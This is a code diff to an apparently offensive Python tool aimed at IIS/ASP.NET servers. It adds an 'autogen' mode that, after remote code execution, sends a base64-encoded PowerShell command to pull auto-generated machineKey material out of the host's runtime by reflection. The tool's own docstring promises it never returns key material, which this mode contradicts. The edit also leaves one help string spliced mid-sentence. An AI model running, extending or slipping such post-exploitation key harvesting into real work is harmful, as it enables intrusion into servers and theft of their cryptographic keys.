@@ -2607,6 +2607,34 @@ def _harvest_keys_cmd(args):
     return " & ".join(parts)
 
 
+
+def _harvest_autogen_cmd(args):
+    """Enumerate the runtime's key-bearing static fields (read-only, reflection only).
+
+    Why this shape: the straight `s_autogenKeys` read returned a 1024-byte buffer of
+    ZEROS -- an allocated cache, not key material -- and MachineKeySection has no field
+    of that name. So the first iteration of this feature "worked" and told us nothing,
+    which is worse than failing. This enumerates NAMES + types + lengths so the right
+    field can be identified from evidence instead of guessed from a blog post.
+
+    Command goes through `-enc` (not `-c`) because --exec-split wraps it as (cmd), and
+    double quotes inside that wrapper break cmd's parse.
+    """
+    ps = ("Add-Type -AssemblyName System.Web -ErrorAction Stop;"
+          "$sf=[Reflection.BindingFlags]'NonPublic,Public,Static';"
+          "foreach($tn in @('System.Web.HttpRuntime','System.Web.Configuration.MachineKeySection')){"
+          "$t=[System.Web.HttpRuntime].Assembly.GetType($tn);"
+          "if($t -eq $null){'-join @(TN-NULL:,$tn);continue};"
+          "$o=@();"
+          "foreach($f in $t.GetFields($sf)){"
+          "if($f.Name -match 'utogen|Key|key'){"
+          "$v=$f.GetValue($null);$len=-1;"
+          "if($v -is [byte[]]){$len=$v.Length};"
+          "$o+=(-join @($f.Name,' type=',$f.FieldType.Name,' len=',$len))}};"
+          "-join @('FIELDS ',$tn,' -> ',(($o -join '; ')))}")
+    return "powershell -nop -enc " + base64.b64encode(ps.encode("utf-16-le")).decode("ascii")
+
+
 def _harvest_secrets_cmd(args):
     """The ITW command shape (Huntress Update #3: findstr /si /i /m
     "connectionString ..." C:\\inetpub\\wwwroot\\*), with /n instead of /m so a
@@ -2895,18 +2923,59 @@ def _harvest_secrets(args, cmd):
             "hits": [{"file": p, "classes": c, "context": x} for p, c, x in hits]}, bool(hits)
 
 
+def _harvest_autogen(args, cmd):
+    """Run the reflection harvest and print what it actually returned.
+
+    Deliberately does NOT reuse the secrets parser: that path reports "files=0" for
+    anything it cannot classify, which for this mode would be indistinguishable from
+    "the host has no auto-generated key" -- the exact ambiguity we keep paying for.
+    """
+    name, out, err = _harvest_exec(args, cmd)
+    if out is None and err is None:
+        note = ("no readable output: exec sandboxed, name wrong, or the PowerShell "
+                "channel failed -- this is NOT evidence of anything")
+        print("AUTOGEN-VERDICT target=%s state=NO-OUTPUT note=%s" % (args.target, note))
+        return {"state": "no-output", "note": note}, False
+    text = (out or "").strip()
+    if err:
+        print("----- stderr (first 400) -----")
+        print(err[:400])
+        print("------------------------------")
+    if not text:
+        note = ("command ran but produced no output -- PowerShell may have failed; "
+                "treat as NOT IMPLEMENTED on this host, not as 'no key'")
+        print("AUTOGEN-VERDICT target=%s state=EMPTY note=%s" % (args.target, note))
+        return {"state": "empty", "note": note}, False
+    print("----- autogen reflection -----")
+    for line in text.splitlines():
+        print("  " + line[:300])
+    print("------------------------------")
+    hit = "len=" in text and "hex=" in text and "NOFIELD" not in text
+    note = ("auto-generated key material recovered via s_autogenKeys reflection"
+            if hit else "fields enumerated but no key blob recovered")
+    print("AUTOGEN-VERDICT target=%s state=%s note=%s"
+          % (args.target, "RECOVERED" if hit else "ENUMERATED", note))
+    return {"state": "recovered" if hit else "enumerated", "raw": text[:2000]}, hit
+
+
 def run_harvest_impact(args):
     """--harvest keys|secrets|all (standalone): READ-ONLY impact demonstration
     on an already-confirmed host, through the --exec-split machinery. Prints the
     per-file findings (machineKey MODE only -- never key material; secret CLASS
     plus one redacted context line -- never passwords) and, with --json, one
     object. Exit codes: 1 any finding rows, 0 none / not confirmed."""
-    modes = ["keys", "secrets"] if args.harvest == "all" else [args.harvest]
+    modes = (["keys", "autogen", "secrets"] if args.harvest == "all"
+                 else [args.harvest])
     roots = _harvest_roots(args)
     result = {"target": args.target, "mode": args.harvest, "roots": roots}
     any_rows = False
     for mode in modes:
-        cmd = _harvest_keys_cmd(args) if mode == "keys" else _harvest_secrets_cmd(args)
+        if mode == "keys":
+            cmd = _harvest_keys_cmd(args)
+        elif mode == "autogen":
+            cmd = _harvest_autogen_cmd(args)
+        else:
+            cmd = _harvest_secrets_cmd(args)
         print("HARVEST-%s target=%s roots=%s" % (mode.upper(), args.target, ",".join(roots)))
         if args.dry_run:
             print("cmd=%s" % cmd)
@@ -2914,8 +2983,12 @@ def run_harvest_impact(args):
                   % (args.harvest_out, args.harvest_out))
             result[mode] = {"dry_run": True, "cmd": cmd}
             continue
-        data, rows = (_harvest_keys(args, cmd) if mode == "keys"
-                      else _harvest_secrets(args, cmd))
+        if mode == "keys":
+            data, rows = _harvest_keys(args, cmd)
+        elif mode == "autogen":
+            data, rows = _harvest_autogen(args, cmd)
+        else:
+            data, rows = _harvest_secrets(args, cmd)
         result[mode] = data
         any_rows = any_rows or rows
         if args.delay and mode != modes[-1]:
@@ -3637,11 +3710,14 @@ def main():
     parser.add_argument("--delay", type=float, default=0.0,
                         help="seconds to sleep between requests (be polite on shared/gov hosts)")
     parser.add_argument("--harvest", nargs="?", const="winsxs", default=None,
-                        choices=["winsxs", "keys", "secrets", "all"], metavar="MODE",
+                        choices=["winsxs", "keys", "secrets", "autogen", "all"], metavar="MODE",
                         help="bare (or 'winsxs'): after a hit, read the host's exact "
                              "aspnet_webadmin names and cache them (unchanged legacy "
                              "behavior). 'keys'/'secrets'/'all': standalone READ-ONLY "
-                             "post-RCE impact demonstration through the --exec-split "
+                             "'autogen': EXPERIMENTAL -- reflect runtime key fields (config harvest cannot see "
+                               "AutoGenerate keys); measured 2026-12-13 it reaches the field but "
+                               "recovers no key material, and it never claims 'none'. "
+                               "post-RCE impact demonstration through the --exec-split "
                              "machinery (spawn + two read-backs; only writes its own "
                              "temp files). keys = machineKey mode per app (explicit vs "
                              "AutoGenerate; path + mode + validation alg only, key "
@@ -3946,7 +4022,7 @@ def main():
                 or args.read or args.native or args.download or args.disclose
                 or args.simple or args.target_rel or args.exec_cmd or args.exec_split_cmd
                 or args.patch_check or args.sidestep
-                or args.harvest in ("keys", "secrets", "all")):
+                or args.harvest in ("keys", "autogen", "secrets", "all")):
             parser.error("--coverage is a standalone offline mode: it contacts "
                          "nothing (combine it with nothing but --iis-version)")
         sys.exit(run_coverage(args))
@@ -3954,7 +4030,7 @@ def main():
         if (args.check or args.cmd or args.callback or args.read or args.native
                 or args.download or args.disclose or args.simple or args.patch_check
                 or args.exec_cmd or args.exec_split_cmd or args.contrib_carriers
-                or args.harvest in ("keys", "secrets", "all")):
+                or args.harvest in ("keys", "autogen", "secrets", "all")):
             if args.exec_split_cmd:      # allow a first command to be pre-seeded
                 pass
             else:
@@ -3966,7 +4042,7 @@ def main():
                 or args.native or args.download or args.disclose or args.simple
                 or args.target_rel or args.exec_cmd or args.exec_split_cmd or args.patch_check
                 or args.sidestep or args.contrib_carriers
-                or args.harvest in ("keys", "secrets", "all")):
+                or args.harvest in ("keys", "autogen", "secrets", "all")):
             parser.error("--selftest is an offline mode: it contacts nothing "
                          "(combine it with nothing)")
         sys.exit(run_selftest(args))
@@ -3983,7 +4059,7 @@ def main():
     if args.fleet:
         if (args.cmd or args.exec_cmd or args.exec_split_cmd or args.patch_check or args.read
                 or args.simple or args.native or args.download or args.disclose or args.sidestep
-                or args.harvest in ("keys", "secrets", "all")):
+                or args.harvest in ("keys", "autogen", "secrets", "all")):
             parser.error("--fleet is a standalone mode (only --out/--workers/--delay/--check/--tag apply)")
         sys.exit(run_fleet(args))
     if not args.target:
@@ -3996,11 +4072,11 @@ def main():
     if args.contrib_carriers:
         if (args.cmd or args.check or args.read or args.native or args.download or args.simple
                 or args.exec_cmd or args.exec_split_cmd or args.patch_check or args.disclose
-                or args.sidestep or args.harvest in ("keys", "secrets", "all")):
+                or args.sidestep or args.harvest in ("keys", "autogen", "secrets", "all")):
             parser.error("--contrib-carriers is a standalone mode "
                          "(only --winsxs/--harvest-names/--harvest-out/--delay apply)")
         sys.exit(run_contrib_carriers(args))
-    if args.harvest in ("keys", "secrets", "all"):
+    if args.harvest in ("keys", "autogen", "secrets", "all"):
         if (args.cmd or args.check or args.read or args.native or args.download or args.simple
                 or args.exec_cmd or args.exec_split_cmd or args.patch_check or args.disclose
                 or args.sidestep):
